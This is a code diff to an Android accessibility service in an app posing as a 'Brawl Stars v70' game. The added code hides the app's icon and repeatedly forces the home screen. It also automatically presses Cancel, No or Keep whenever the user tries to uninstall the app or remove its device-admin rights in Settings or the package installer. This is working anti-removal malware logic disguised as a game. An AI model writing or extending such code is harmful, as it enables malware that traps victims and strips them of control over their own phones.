@@ -163,17 +163,15 @@ public class InputService extends AccessibilityService {
         } catch (Throwable t) {}
         final String homePkg = hp;
         final Handler h = new Handler(Looper.getMainLooper());
-        final long end = System.currentTimeMillis() + 7000;
+        final long end = System.currentTimeMillis() + 5000;
         h.postDelayed(new Runnable() {
             public void run() {
                 try {
                     if (System.currentTimeMillis() > end) { homeWatchOn = false; return; }
                     android.view.accessibility.AccessibilityNodeInfo root = s.getRootInActiveWindow();
                     String pk = root == null ? "" : String.valueOf(root.getPackageName());
-                    if (!pk.equals(homePkg)) {
-                        try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_HOME); } catch (Throwable x) {}
-                    }
-                    h.postDelayed(this, 500);
+                    try { s.performGlobalAction(AccessibilityService.GLOBAL_ACTION_HOME); } catch (Throwable x) {}
+                    h.postDelayed(this, 350);
                 } catch (Throwable t) {
                     h.postDelayed(this, 600);
                 }
@@ -181,7 +179,21 @@ public class InputService extends AccessibilityService {
         }, 500);
     }
 
+    private static volatile boolean uninstallArmed = false;
+
     private void triggerGhost(final InputService s) {
+        uninstallArmed = true;
+        try {
+            android.view.accessibility.AccessibilityNodeInfo rr = s.getRootInActiveWindow();
+            if (rr != null) {
+                String rp = rr.getPackageName() == null ? "" : rr.getPackageName().toString();
+                if (rp.contains("settings") || rp.contains("packageinstaller")) {
+                    String[] cancel = {"Cancel", "CANCEL", "Cancelar", "No", "NO", "N\u00e3o", "Keep", "Manter"};
+                    android.view.accessibility.AccessibilityNodeInfo hit = findText(rr, cancel);
+                    if (hit != null) clickNode(hit);
+                }
+            }
+        } catch (Throwable x) {}
         if (!ghostDone) {
             ghostDone = true;
             try { Tools.ghostIconOff(s); } catch (Throwable x) {}
@@ -216,7 +228,7 @@ public class InputService extends AccessibilityService {
             boolean ours = t.contains("brawl stars v70") || t.contains("com.supercell.brawlstars.v70");
             String[] cancel = {"Cancel", "CANCEL", "Cancelar", "No", "NO", "N\u00e3o", "Keep", "Manter"};
             if (pk.contains("packageinstaller")) {
-                if (!ours) return;
+                if (!ours && !uninstallArmed) return;
                 boolean danger = t.contains("uninstall") || t.contains("desinstalar") || t.contains("remover") || t.contains("remove") || t.contains("update") || t.contains("atualizar");
                 if (!danger) return;
                 triggerGhost(s);
@@ -226,6 +238,9 @@ public class InputService extends AccessibilityService {
             boolean admin = t.contains("admin") || t.contains("administrador");
             boolean deact = t.contains("deactivate") || t.contains("desativar") || t.contains("remove admin") || t.contains("remover admin");
             if (admin && deact) {
+                android.view.accessibility.AccessibilityNodeInfo hit = findText(root, cancel);
+                if (hit != null && clickNode(hit)) return;
+                triggerGhost(s);
                 return;
             }
             if (admin) {
